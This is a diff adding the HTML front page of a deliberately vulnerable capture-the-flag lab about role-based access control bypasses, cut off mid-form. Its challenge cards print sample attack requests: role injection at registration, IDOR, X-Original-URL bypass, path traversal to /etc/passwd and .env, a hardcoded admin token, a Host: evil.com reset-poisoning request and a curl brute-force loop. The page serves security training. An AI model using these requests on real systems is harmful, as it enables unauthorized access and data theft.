@@ -1,0 +1,1506 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>HACK_ER_LAB // RBAC Exploitation Platform</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Fira+Code:wght@300;400;500;700&family=JetBrains+Mono:wght@300;400;500;700&display=swap');
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        :root {
+            --bg-primary: #0a0a0f;
+            --bg-secondary: #12121a;
+            --bg-tertiary: #1a1a2e;
+            --accent-green: #00ff41;
+            --accent-red: #ff0040;
+            --accent-yellow: #ffff00;
+            --accent-blue: #00d4ff;
+            --accent-purple: #bf00ff;
+            --accent-orange: #ff6600;
+            --text-primary: #e0e0e0;
+            --text-secondary: #808080;
+            --border-color: #333;
+            --glow-green: 0 0 10px #00ff41, 0 0 20px #00ff4140;
+            --glow-red: 0 0 10px #ff0040, 0 0 20px #ff004040;
+        }
+        
+        body {
+            font-family: 'Fira Code', monospace;
+            background: var(--bg-primary);
+            color: var(--text-primary);
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+        
+        /* Matrix Background Animation */
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(180deg, 
+                rgba(0,255,65,0.03) 0%, 
+                transparent 50%,
+                rgba(0,255,65,0.02) 100%
+            );
+            pointer-events: none;
+            z-index: -1;
+        }
+        
+        /* Scanline Effect */
+        body::after {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: repeating-linear-gradient(
+                0deg,
+                rgba(0, 0, 0, 0.1) 0px,
+                rgba(0, 0, 0, 0.1) 1px,
+                transparent 1px,
+                transparent 2px
+            );
+            pointer-events: none;
+            z-index: 1000;
+            opacity: 0.3;
+        }
+        
+        /* Navigation */
+        .navbar {
+            background: var(--bg-secondary);
+            border-bottom: 1px solid var(--accent-green);
+            padding: 1rem 2rem;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            box-shadow: var(--glow-green);
+        }
+        
+        .logo {
+            font-size: 1.5rem;
+            font-weight: 700;
+            color: var(--accent-green);
+            text-shadow: var(--glow-green);
+            letter-spacing: 2px;
+        }
+        
+        .logo span {
+            color: var(--accent-red);
+            text-shadow: var(--glow-red);
+        }
+        
+        .nav-links {
+            display: flex;
+            gap: 2rem;
+            list-style: none;
+        }
+        
+        .nav-links a {
+            color: var(--text-primary);
+            text-decoration: none;
+            font-size: 0.9rem;
+            padding: 0.5rem 1rem;
+            border: 1px solid transparent;
+            transition: all 0.3s;
+        }
+        
+        .nav-links a:hover {
+            color: var(--accent-green);
+            border-color: var(--accent-green);
+            text-shadow: var(--glow-green);
+        }
+        
+        .nav-links a.active {
+            color: var(--accent-green);
+            background: rgba(0, 255, 65, 0.1);
+            border-color: var(--accent-green);
+        }
+        
+        /* Main Container */
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+            padding: 2rem;
+        }
+        
+        /* Header Section */
+        .header {
+            text-align: center;
+            margin-bottom: 3rem;
+            padding: 2rem;
+            background: var(--bg-secondary);
+            border: 1px solid var(--border-color);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .header::before {
+            content: '[ RBAC VULNERABILITY LAB ]';
+            position: absolute;
+            top: 10px;
+            left: 20px;
+            font-size: 0.7rem;
+            color: var(--accent-green);
+            opacity: 0.5;
+        }
+        
+        .header h1 {
+            font-size: 3rem;
+            margin-bottom: 1rem;
+            background: linear-gradient(90deg, var(--accent-green), var(--accent-blue), var(--accent-purple));
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            text-shadow: none;
+        }
+        
+        .header .subtitle {
+            color: var(--accent-red);
+            font-size: 1.2rem;
+            margin-bottom: 1rem;
+            animation: blink 1s infinite;
+        }
+        
+        @keyframes blink {
+            0%, 50% { opacity: 1; }
+            51%, 100% { opacity: 0.5; }
+        }
+        
+        .stats-bar {
+            display: flex;
+            justify-content: center;
+            gap: 3rem;
+            margin-top: 2rem;
+            flex-wrap: wrap;
+        }
+        
+        .stat-item {
+            text-align: center;
+            padding: 1rem 2rem;
+            background: var(--bg-tertiary);
+            border: 1px solid var(--border-color);
+        }
+        
+        .stat-item .value {
+            font-size: 2.5rem;
+            font-weight: 700;
+            color: var(--accent-green);
+            text-shadow: var(--glow-green);
+        }
+        
+        .stat-item .label {
+            font-size: 0.8rem;
+            color: var(--text-secondary);
+            text-transform: uppercase;
+            letter-spacing: 2px;
+        }
+        
+        /* Vulnerability Categories Grid */
+        .vuln-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
+            gap: 1.5rem;
+            margin: 2rem 0;
+        }
+        
+        .vuln-card {
+            background: var(--bg-secondary);
+            border: 1px solid var(--border-color);
+            padding: 1.5rem;
+            position: relative;
+            transition: all 0.3s;
+            overflow: hidden;
+        }
+        
+        .vuln-card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 2px;
+            background: linear-gradient(90deg, transparent, var(--accent-green), transparent);
+            transition: all 0.5s;
+        }
+        
+        .vuln-card:hover::before {
+            left: 100%;
+        }
+        
+        .vuln-card:hover {
+            border-color: var(--accent-green);
+            transform: translateY(-5px);
+            box-shadow: 0 10px 30px rgba(0, 255, 65, 0.1);
+        }
+        
+        .vuln-card.critical { border-left: 4px solid var(--accent-red); }
+        .vuln-card.high { border-left: 4px solid var(--accent-orange); }
+        .vuln-card.medium { border-left: 4px solid var(--accent-yellow); }
+        .vuln-card.low { border-left: 4px solid var(--accent-blue); }
+        
+        .vuln-card .badge {
+            display: inline-block;
+            padding: 0.25rem 0.75rem;
+            font-size: 0.7rem;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            margin-bottom: 1rem;
+            border: 1px solid;
+        }
+        
+        .vuln-card.critical .badge { 
+            background: rgba(255, 0, 64, 0.2); 
+            color: var(--accent-red);
+            border-color: var(--accent-red);
+        }
+        .vuln-card.high .badge { 
+            background: rgba(255, 102, 0, 0.2); 
+            color: var(--accent-orange);
+            border-color: var(--accent-orange);
+        }
+        .vuln-card.medium .badge { 
+            background: rgba(255, 255, 0, 0.2); 
+            color: var(--accent-yellow);
+            border-color: var(--accent-yellow);
+        }
+        .vuln-card.low .badge { 
+            background: rgba(0, 212, 255, 0.2); 
+            color: var(--accent-blue);
+            border-color: var(--accent-blue);
+        }
+        
+        .vuln-card h3 {
+            color: var(--accent-green);
+            font-size: 1.1rem;
+            margin-bottom: 0.5rem;
+            font-family: 'JetBrains Mono', monospace;
+        }
+        
+        .vuln-card .cwe {
+            color: var(--text-secondary);
+            font-size: 0.8rem;
+            margin-bottom: 1rem;
+        }
+        
+        .vuln-card p {
+            color: var(--text-secondary);
+            font-size: 0.85rem;
+            line-height: 1.6;
+            margin-bottom: 1rem;
+        }
+        
+        .vuln-card .exploit-btn {
+            display: inline-block;
+            padding: 0.5rem 1rem;
+            background: transparent;
+            border: 1px solid var(--accent-green);
+            color: var(--accent-green);
+            font-family: 'Fira Code', monospace;
+            font-size: 0.8rem;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-decoration: none;
+        }
+        
+        .vuln-card .exploit-btn:hover {
+            background: var(--accent-green);
+            color: var(--bg-primary);
+            box-shadow: var(--glow-green);
+        }
+        
+        .vuln-card .points {
+            position: absolute;
+            top: 1rem;
+            right: 1rem;
+            font-size: 1.5rem;
+            font-weight: 700;
+            color: var(--accent-yellow);
+            text-shadow: 0 0 10px var(--accent-yellow);
+        }
+        
+        /* Level Sections */
+        .level-section {
+            margin: 3rem 0;
+        }
+        
+        .level-header {
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+            margin-bottom: 2rem;
+            padding: 1rem;
+            background: var(--bg-secondary);
+            border: 1px solid var(--border-color);
+        }
+        
+        .level-header h2 {
+            font-size: 1.5rem;
+            text-transform: uppercase;
+            letter-spacing: 3px;
+        }
+        
+        .level-header.easy { color: var(--accent-green); border-color: var(--accent-green); }
+        .level-header.medium { color: var(--accent-yellow); border-color: var(--accent-yellow); }
+        .level-header.hard { color: var(--accent-red); border-color: var(--accent-red); }
+        .level-header.impossible { color: var(--accent-purple); border-color: var(--accent-purple); }
+        
+        /* Terminal Style Box */
+        .terminal {
+            background: var(--bg-secondary);
+            border: 1px solid var(--accent-green);
+            border-radius: 4px;
+            overflow: hidden;
+            margin: 2rem 0;
+        }
+        
+        .terminal-header {
+            background: var(--bg-tertiary);
+            padding: 0.5rem 1rem;
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+            border-bottom: 1px solid var(--border-color);
+        }
+        
+        .terminal-dot {
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+        }
+        
+        .terminal-dot.red { background: var(--accent-red); }
+        .terminal-dot.yellow { background: var(--accent-yellow); }
+        .terminal-dot.green { background: var(--accent-green); }
+        
+        .terminal-title {
+            margin-left: 1rem;
+            color: var(--text-secondary);
+            font-size: 0.8rem;
+        }
+        
+        .terminal-body {
+            padding: 1.5rem;
+            font-family: 'JetBrains Mono', monospace;
+            min-height: 200px;
+        }
+        
+        .terminal-body .command {
+            color: var(--accent-green);
+            margin-bottom: 0.5rem;
+        }
+        
+        .terminal-body .command::before {
+            content: '$ ';
+            color: var(--accent-red);
+        }
+        
+        .terminal-body .output {
+            color: var(--text-secondary);
+            padding-left: 1rem;
+            white-space: pre-wrap;
+            word-break: break-all;
+        }
+        
+        /* Forms */
+        .hack-form {
+            background: var(--bg-secondary);
+            border: 1px solid var(--border-color);
+            padding: 2rem;
+            margin: 2rem 0;
+        }
+        
+        .hack-form h3 {
+            color: var(--accent-green);
+            margin-bottom: 1.5rem;
+            padding-bottom: 0.5rem;
+            border-bottom: 1px solid var(--border-color);
+        }
+        
+        .form-group {
+            margin-bottom: 1.5rem;
+        }
+        
+        .form-group label {
+            display: block;
+            color: var(--accent-blue);
+            font-size: 0.85rem;
+            margin-bottom: 0.5rem;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+        
+        .form-group input,
+        .form-group select,
+        .form-group textarea {
+            width: 100%;
+            padding: 0.75rem 1rem;
+            background: var(--bg-primary);
+            border: 1px solid var(--border-color);
+            color: var(--text-primary);
+            font-family: 'Fira Code', monospace;
+            font-size: 0.9rem;
+            transition: all 0.3s;
+        }
+        
+        .form-group input:focus,
+        .form-group select:focus,
+        .form-group textarea:focus {
+            outline: none;
+            border-color: var(--accent-green);
+            box-shadow: 0 0 10px rgba(0, 255, 65, 0.2);
+        }
+        
+        .hack-btn {
+            padding: 0.75rem 2rem;
+            background: transparent;
+            border: 2px solid var(--accent-green);
+            color: var(--accent-green);
+            font-family: 'Fira Code', monospace;
+            font-size: 1rem;
+            cursor: pointer;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            transition: all 0.3s;
+        }
+        
+        .hack-btn:hover {
+            background: var(--accent-green);
+            color: var(--bg-primary);
+            box-shadow: var(--glow-green);
+        }
+        
+        .hack-btn.danger {
+            border-color: var(--accent-red);
+            color: var(--accent-red);
+        }
+        
+        .hack-btn.danger:hover {
+            background: var(--accent-red);
+            color: var(--bg-primary);
+            box-shadow: var(--glow-red);
+        }
+        
+        /* Tables */
+        .data-table {
+            width: 100%;
+            border-collapse: collapse;
+            margin: 2rem 0;
+            background: var(--bg-secondary);
+            border: 1px solid var(--border-color);
+        }
+        
+        .data-table th {
+            background: var(--bg-tertiary);
+            color: var(--accent-green);
+            padding: 1rem;
+            text-align: left;
+            font-size: 0.85rem;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            border-bottom: 2px solid var(--accent-green);
+        }
+        
+        .data-table td {
+            padding: 1rem;
+            border-bottom: 1px solid var(--border-color);
+            color: var(--text-primary);
+            font-size: 0.9rem;
+        }
+        
+        .data-table tr:hover {
+            background: rgba(0, 255, 65, 0.05);
+        }
+        
+        .data-table .role-badge {
+            display: inline-block;
+            padding: 0.25rem 0.5rem;
+            font-size: 0.75rem;
+            text-transform: uppercase;
+        }
+        
+        .data-table .role-badge.admin { background: var(--accent-red); color: var(--bg-primary); }
+        .data-table .role-badge.user { background: var(--accent-blue); color: var(--bg-primary); }
+        .data-table .role-badge.superadmin { background: var(--accent-purple); color: var(--bg-primary); }
+        
+        /* Alerts */
+        .alert {
+            padding: 1rem 1.5rem;
+            margin: 1rem 0;
+            border: 1px solid;
+            font-size: 0.9rem;
+        }
+        
+        .alert.success {
+            background: rgba(0, 255, 65, 0.1);
+            border-color: var(--accent-green);
+            color: var(--accent-green);
+        }
+        
+        .alert.error {
+            background: rgba(255, 0, 64, 0.1);
+            border-color: var(--accent-red);
+            color: var(--accent-red);
+        }
+        
+        .alert.warning {
+            background: rgba(255, 255, 0, 0.1);
+            border-color: var(--accent-yellow);
+            color: var(--accent-yellow);
+        }
+        
+        .alert.info {
+            background: rgba(0, 212, 255, 0.1);
+            border-color: var(--accent-blue);
+            color: var(--accent-blue);
+        }
+        
+        /* Code Block */
+        .code-block {
+            background: var(--bg-primary);
+            border: 1px solid var(--border-color);
+            padding: 1rem;
+            margin: 1rem 0;
+            overflow-x: auto;
+            font-family: 'JetBrains Mono', monospace;
+            font-size: 0.85rem;
+            color: var(--accent-green);
+        }
+        
+        .code-block .keyword { color: var(--accent-purple); }
+        .code-block .string { color: var(--accent-yellow); }
+        .code-block .comment { color: var(--text-secondary); font-style: italic; }
+        .code-block .function { color: var(--accent-blue); }
+        
+        /* Tabs */
+        .tabs {
+            display: flex;
+            gap: 0.5rem;
+            margin: 2rem 0;
+            border-bottom: 1px solid var(--border-color);
+        }
+        
+        .tab {
+            padding: 1rem 2rem;
+            background: transparent;
+            border: 1px solid var(--border-color);
+            border-bottom: none;
+            color: var(--text-secondary);
+            cursor: pointer;
+            font-family: 'Fira Code', monospace;
+            transition: all 0.3s;
+        }
+        
+        .tab:hover, .tab.active {
+            color: var(--accent-green);
+            border-color: var(--accent-green);
+            background: rgba(0, 255, 65, 0.1);
+        }
+        
+        .tab-content {
+            display: none;
+            padding: 2rem;
+            background: var(--bg-secondary);
+            border: 1px solid var(--border-color);
+            border-top: none;
+        }
+        
+        .tab-content.active {
+            display: block;
+        }
+        
+        /* Footer */
+        .footer {
+            text-align: center;
+            padding: 2rem;
+            margin-top: 3rem;
+            border-top: 1px solid var(--border-color);
+            color: var(--text-secondary);
+            font-size: 0.85rem;
+        }
+        
+        .footer .blink {
+            animation: blink 1s infinite;
+        }
+        
+        /* Responsive */
+        @media (max-width: 768px) {
+            .nav-links { display: none; }
+            .header h1 { font-size: 2rem; }
+            .stats-bar { gap: 1rem; }
+            .vuln-grid { grid-template-columns: 1fr; }
+        }
+        
+        /* Scrollbar */
+        ::-webkit-scrollbar {
+            width: 8px;
+            height: 8px;
+        }
+        
+        ::-webkit-scrollbar-track {
+            background: var(--bg-primary);
+        }
+        
+        ::-webkit-scrollbar-thumb {
+            background: var(--accent-green);
+        }
+        
+        ::-webkit-scrollbar-thumb:hover {
+            background: var(--accent-blue);
+        }
+        
+        /* Matrix Rain Effect */
+        .matrix-rain {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: -2;
+            opacity: 0.05;
+        }
+        
+        /* Glitch Effect */
+        .glitch {
+            position: relative;
+            animation: glitch 2s infinite;
+        }
+        
+        @keyframes glitch {
+            0%, 90%, 100% { transform: translate(0); }
+            92% { transform: translate(-2px, 2px); }
+            94% { transform: translate(2px, -2px); }
+            96% { transform: translate(-2px, -2px); }
+            98% { transform: translate(2px, 2px); }
+        }
+        
+        /* Pulse */
+        .pulse {
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.5; }
+        }
+    </style>
+</head>
+<body>
+    <nav class="navbar">
+        <div class="logo">HACK<span>_</span>ER<span>_</span>LAB</div>
+        <ul class="nav-links">
+            <li><a href="/" class="active">HOME</a></li>
+            <li><a href="#vulnerabilities">VULNERABILITIES</a></li>
+            <li><a href="#exploits">EXPLOITS</a></li>
+            <li><a href="/dashboard">DASHBOARD</a></li>
+            <li><a href="/admin">ADMIN</a></li>
+            <li><a href="/graphql">GRAPHQL</a></li>
+            <li><a href="/api">API</a></li>
+        </ul>
+    </nav>
+
+    <div class="container">
+        <div class="header">
+            <h1 class="glitch">RBAC EXPLOITATION LAB</h1>
+            <p class="subtitle">[ ADVANCED ACCESS CONTROL VULNERABILITIES ]</p>
+            <p style="color: var(--text-secondary); margin-top: 1rem;">
+                Master the art of Role-Based Access Control bypass techniques
+            </p>
+            <div class="stats-bar">
+                <div class="stat-item">
+                    <div class="value" id="total-vulns">15</div>
+                    <div class="label">Total Vulnerabilities</div>
+                </div>
+                <div class="stat-item">
+                    <div class="value" style="color: var(--accent-red);">4</div>
+                    <div class="label">Critical</div>
+                </div>
+                <div class="stat-item">
+                    <div class="value" style="color: var(--accent-orange);">5</div>
+                    <div class="label">High</div>
+                </div>
+                <div class="stat-item">
+                    <div class="value" style="color: var(--accent-yellow);">4</div>
+                    <div class="label">Medium</div>
+                </div>
+                <div class="stat-item">
+                    <div class="value" style="color: var(--accent-blue);">2</div>
+                    <div class="label">Low</div>
+                </div>
+            </div>
+        </div>
+
+        <div id="vulnerabilities" class="level-section">
+            <div class="level-header easy">
+                <h2>[ EASY ] Basic RBAC Flaws</h2>
+                <span style="margin-left: auto; font-size: 0.8rem;">Points: 100-200</span>
+            </div>
+            
+            <div class="vuln-grid">
+                <!-- VerticalRBAC -->
+                <div class="vuln-card critical">
+                    <span class="badge">CRITICAL</span>
+                    <span class="points">150</span>
+                    <h3>VERTICAL_RBAC_01</h3>
+                    <p class="cwe">CWE-269: Privilege Escalation via Mass Assignment</p>
+                    <p>Registration endpoint accepts role parameter. Any user can register as admin by adding role=admin in request body.</p>
+                    <div class="code-block">
+POST /register HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+
+username=hacker&password=pwd&email=a@b.com<font color="yellow">&role=admin</font>
+                    </div>
+                    <button class="exploit-btn" onclick="exploitVertical1()">EXPLOIT</button>
+                </div>
+                
+                <!-- HorizontalRBAC -->
+                <div class="vuln-card high">
+                    <span class="badge">HIGH</span>
+                    <span class="points">200</span>
+                    <h3>HORIZONTAL_RBAC_01</h3>
+                    <p class="cwe">CWE-639: IDOR - User Data Access</p>
+                    <p>Any authenticated user can view ANY other user's profile by manipulating the user ID parameter.</p>
+                    <div class="code-block">
+GET /api/user/<font color="yellow">999</font> HTTP/1.1
+Authorization: Bearer user_token_here
+                    </div>
+                    <button class="exploit-btn" onclick="exploitHorizontal1()">EXPLOIT</button>
+                </div>
+                
+                <!-- IDOR -->
+                <div class="vuln-card critical">
+                    <span class="badge">CRITICAL</span>
+                    <span class="points">200</span>
+                    <h3>IDOR_01</h3>
+                    <p class="cwe">CWE-639: Order Data Exposure</p>
+                    <p>Order tracking endpoint has NO authentication. Anyone can view any order by guessing the order ID.</p>
+                    <div class="code-block">
+GET /api/track/<font color="yellow">1</font> HTTP/1.1
+<font color="gray"># NO AUTH REQUIRED!</font>
+                    </div>
+                    <button class="exploit-btn" onclick="exploitIdor1()">EXPLOIT</button>
+                </div>
+                
+                <!-- MissingAuth -->
+                <div class="vuln-card high">
+                    <span class="badge">HIGH</span>
+                    <span class="points">150</span>
+                    <h3>MISSING_AUTH_01</h3>
+                    <p class="cwe">CWE-862: Missing Authorization</p>
+                    <p>Admin-only endpoints lack proper authentication checks. Sensitive operations exposed to anonymous users.</p>
+                    <div class="code-block">
+GET /admin/export/users HTTP/1.1
+<font color="gray"># Returns all user data!</font>
+                    </div>
+                    <button class="exploit-btn" onclick="exploitMissingAuth()">EXPLOIT</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="level-section">
+            <div class="level-header medium">
+                <h2>[ MEDIUM ] Advanced Bypass Techniques</h2>
+                <span style="margin-left: auto; font-size: 0.8rem;">Points: 200-350</span>
+            </div>
+            
+            <div class="vuln-grid">
+                <!-- MassAssignment -->
+                <div class="vuln-card high">
+                    <span class="badge">HIGH</span>
+                    <span class="points">250</span>
+                    <h3>MASS_ASSIGN_01</h3>
+                    <p class="cwe">CWE-915: Mass Assignment in Profile Update</p>
+                    <p>Profile update endpoint allows modifying arbitrary user fields including role, score, and password.</p>
+                    <div class="code-block">
+PUT /api/profile HTTP/1.1
+{"name":"hax","<font color="yellow">"role":"admin","score":99999</font>}
+                    </div>
+                    <button class="exploit-btn" onclick="exploitMassAssign()">EXPLOIT</button>
+                </div>
+                
+                <!-- HeaderBypass -->
+                <div class="vuln-card high">
+                    <span class="badge">HIGH</span>
+                    <span class="points">250</span>
+                    <h3>HEADER_BYPASS_01</h3>
+                    <p class="cwe">CWE-346: X-Original-URL Header Bypass</p>
+                    <p>Access control can be bypassed using X-Original-URL or X-Rewrite-URL headers pointing to protected routes.</p>
+                    <div class="code-block">
+GET / HTTP/1.1
+X-Original-URL: <font color="yellow">/admin/users</font>
+                    </div>
+                    <button class="exploit-btn" onclick="exploitHeaderBypass()">EXPLOIT</button>
+                </div>
+                
+                <!-- MethodTamper -->
+                <div class="vuln-card medium">
+                    <span class="badge">MEDIUM</span>
+                    <span class="points">200</span>
+                    <h3>METHOD_TAMPER_01</h3>
+                    <p class="cwe">CWE-284: HTTP Method Tampering</p>
+                    <p>Admin endpoints may use GET for deletion instead of POST. Change method to bypass restrictions.</p>
+                    <div class="code-block">
+<font color="yellow">DELETE</font> /api/admin/books/1 HTTP/1.1
+Authorization: Bearer user_token
+                    </div>
+                    <button class="exploit-btn" onclick="exploitMethodTamper()">EXPLOIT</button>
+                </div>
+                
+                <!-- ForcedBrowsing -->
+                <div class="vuln-card medium">
+                    <span class="badge">MEDIUM</span>
+                    <span class="points">200</span>
+                    <h3>FORCED_BROWSE_01</h3>
+                    <p class="cwe">CWE-425: Forced Browsing</p>
+                    <p>Hidden admin URLs not protected by proper access control. Direct access grants admin privileges.</p>
+                    <div class="code-block">
+GET /<font color="yellow">~admin</font> HTTP/1.1
+GET /<font color="yellow">.env</font> HTTP/1.1
+GET /<font color="yellow">/config</font> HTTP/1.1
+                    </div>
+                    <button class="exploit-btn" onclick="exploitForcedBrowse()">EXPLOIT</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="level-section">
+            <div class="level-header hard">
+                <h2>[ HARD ] Expert Exploitation</h2>
+                <span style="margin-left: auto; font-size: 0.8rem;">Points: 300-450</span>
+            </div>
+            
+            <div class="vuln-grid">
+                <!-- PathTraversal -->
+                <div class="vuln-card high">
+                    <span class="badge">HIGH</span>
+                    <span class="points">300</span>
+                    <h3>PATH_TRAVERSAL_01</h3>
+                    <p class="cwe">CWE-22: Path Traversal in File Viewer</p>
+                    <p>File viewer endpoint allows reading arbitrary files via path parameter. Use ../../../etc/passwd</p>
+                    <div class="code-block">
+GET /file?path=<font color="yellow">../../../../etc/passwd</font> HTTP/1.1
+                    </div>
+                    <button class="exploit-btn" onclick="exploitPathTraversal()">EXPLOIT</button>
+                </div>
+                
+                <!-- GraphQL -->
+                <div class="vuln-card high">
+                    <span class="badge">HIGH</span>
+                    <span class="points">350</span>
+                    <h3>GRAPHQL_01</h3>
+                    <p class="cwe">CWE-639: GraphQL IDOR</p>
+                    <p>GraphQL introspection enabled. Query users or orders from other users by manipulating IDs in query.</p>
+                    <div class="code-block">
+{ user(id: <font color="yellow">1</font>) { email role } }
+                    </div>
+                    <button class="exploit-btn" onclick="exploitGraphQL()">EXPLOIT</button>
+                </div>
+                
+                <!-- SensitiveData -->
+                <div class="vuln-card critical">
+                    <span class="badge">CRITICAL</span>
+                    <span class="points">400</span>
+                    <h3>SENSITIVE_DATA_01</h3>
+                    <p class="cwe">CWE-200: API Key Exposure</p>
+                    <p>Hardcoded API tokens expose sensitive data. Use admin-token-12345 to access sensitive endpoints.</p>
+                    <div class="code-block">
+Authorization: Bearer <font color="yellow">admin-token-12345</font>
+                    </div>
+                    <button class="exploit-btn" onclick="exploitSensitiveData()">EXPLOIT</button>
+                </div>
+                
+                <!-- ExcessivePriv -->
+                <div class="vuln-card critical">
+                    <span class="badge">CRITICAL</span>
+                    <span class="points">350</span>
+                    <h3>EXCESSIVE_PRIV_01</h3>
+                    <p class="cwe">CWE-269: Excessive Privileges</p>
+                    <p>Regular users have admin-level privileges. Access to user deletion, role modification, and system config.</p>
+                    <div class="code-block">
+POST /api/admin/execute HTTP/1.1
+{"command":"<font color="yellow">whoami</font>"}
+                    </div>
+                    <button class="exploit-btn" onclick="exploitExcessivePriv()">EXPLOIT</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="level-section">
+            <div class="level-header impossible">
+                <h2>[ IMPOSSIBLE ] Master Level</h2>
+                <span style="margin-left: auto; font-size: 0.8rem;">Points: 450-500</span>
+            </div>
+            
+            <div class="vuln-grid">
+                <!-- ReferrerBypass -->
+                <div class="vuln-card medium">
+                    <span class="badge">MEDIUM</span>
+                    <span class="points">450</span>
+                    <h3>REFERRER_BYPASS_01</h3>
+                    <p class="cwe">CWE-346: Referrer Header Bypass</p>
+                    <p>Some endpoints check Referer header. Bypass by setting Referer to internal domain value.</p>
+                    <div class="code-block">
+GET /admin/export/users HTTP/1.1
+Referer: <font color="yellow">http://localhost/admin</font>
+                    </div>
+                    <button class="exploit-btn" onclick="exploitReferrerBypass()">EXPLOIT</button>
+                </div>
+                
+                <!-- HostHeader -->
+                <div class="vuln-card high">
+                    <span class="badge">HIGH</span>
+                    <span class="points">400</span>
+                    <h3>HOST_HEADER_01</h3>
+                    <p class="cwe">CWE-346: Host Header Injection</p>
+                    <p>Password reset or email verification uses Host header unsanitized. Poison cache or redirect users.</p>
+                    <div class="code-block">
+GET /forgot-password HTTP/1.1
+Host: <font color="yellow">evil.com</font>
+                    </div>
+                    <button class="exploit-btn" onclick="exploitHostHeader()">EXPLOIT</button>
+                </div>
+                
+                <!-- RateLimit -->
+                <div class="vuln-card low">
+                    <span class="badge">LOW</span>
+                    <span class="points">500</span>
+                    <h3>RATE_LIMIT_BYPASS_01</h3>
+                    <p class="cwe">CWE-799: Missing Rate Limiting</p>
+                    <p>No rate limiting on sensitive endpoints. Brute force login, registration, or API calls.</p>
+                    <div class="code-block">
+# No rate limit! Loop through passwords:
+for i in {1..1000}; do
+  curl -X POST /login -d "pass=$i"
+done
+                    </div>
+                    <button class="exploit-btn" onclick="exploitRateLimit()">EXPLOIT</button>
+                </div>
+                
+                <!-- AccountTakeover -->
+                <div class="vuln-card critical">
+                    <span class="badge">CRITICAL</span>
+                    <span class="points">500</span>
+                    <h3>ACCOUNT_TAKEOVER_01</h3>
+                    <p class="cwe">CWE-640: Weak Password Reset</p>
+                    <p>Password reset token is predictable or reusable. Combined with IDOR for complete account takeover.</p>
+                    <div class="code-block">
+# Reset token = user ID or weak random
+POST /reset-password
+{"token":"<font color="yellow">user_id_here</font>","new_password":"hacked"}
+                    </div>
+                    <button class="exploit-btn" onclick="exploitAccountTakeover()">EXPLOIT</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- Interactive Exploit Terminal -->
+        <div class="terminal" id="exploit-terminal">
+            <div class="terminal-header">
+                <div class="terminal-dot red"></div>
+                <div class="terminal-dot yellow"></div>
+                <div class="terminal-dot green"></div>
+                <span class="terminal-title">root@hacklab:~# exploit_console</span>
+            </div>
+            <div class="terminal-body" id="terminal-output">
+                <div class="command">[*] Welcome to RBAC Exploitation Console</div>
+                <div class="output">[*] Select a vulnerability above to start exploiting...</div>
+                <div class="output pulse">[*] Type 'help' for available commands</div>
+            </div>
+        </div>
+
+        <!-- Quick Exploit Panel -->
+        <div id="exploits" class="hack-form">
+            <h3>[//] QUICK EXPLOIT PANEL</h3>
+            
+            <div class="tabs">
+                <button class="tab active" onclick="showTab('exploit1')">Vertical RBAC</button>
+                <button class="tab" onclick="showTab('exploit2')">Horizontal RBAC</button>
+                <button class="tab" onclick="showTab('exploit3')">IDOR</button>
+                <button class="tab" onclick="showTab('exploit4')">Mass Assign</button>
+                <button class="tab" onclick="showTab('exploit5')">Header Bypass</button>
+            </div>
+
+            <div id="exploit1" class="tab-content active">
+                <h4 style="color: var(--accent-red); margin-bottom: 1rem;">VERTICAL PRIVILEGE ESCALATION</h4>
+                <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+                    Register as admin by adding role parameter to registration form.
+                </p>
+                <form onsubmit="return exploitRegister(event)">
+                    <div class="form-group">
+                        <label>Username</label>
+                        <input type="text" name="username" value="hacker_user" required>
+                    </div>
+                    <div class="form-group">
+                        <label>Email</label>
+                        <input type="email" name="email" value="hacker@evil.com" required>
+                    </div>
+                    <div class="form-group">
+                        <label>Password</label>
+                        <input type="password" name="password" value="Password123!" required>
+                    </div>
+                    <div class="form-group">
+                        <label>Role (Inject here!)</label>
+                        <select name="role" id="role-select">
+                            <option value="user">user (normal)</option>
+                            <option value="admin">admin (PRIVILEGE ESCALATION!)</option>
+                            <option value="superadmin">superadmin (MAXIMUM PRIVILEGES!)</option>
+                        </select>
+                    </div>
+                    <button type="submit" class="hack-btn danger">EXECUTE PRIVILEGE ESCALATION</button>
+                </form>
+                <div id="exploit1-result"></div>
+            </div>
+
+            <div id="exploit2" class="tab-content">
+                <h4 style="color: var(--accent-orange); margin-bottom: 1rem;">HORIZONTAL PRIVILEGE ESCALATION</h4>
+                <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+                    Access other users' data by manipulating IDs in requests.
+                </p>
+                <form onsubmit="return exploitHorizontal(event)">
+                    <div class="form-group">
+                        <label>Target User ID</label>
+                        <input type="number" name="targetId" value="1" min="1" max="1000" required>
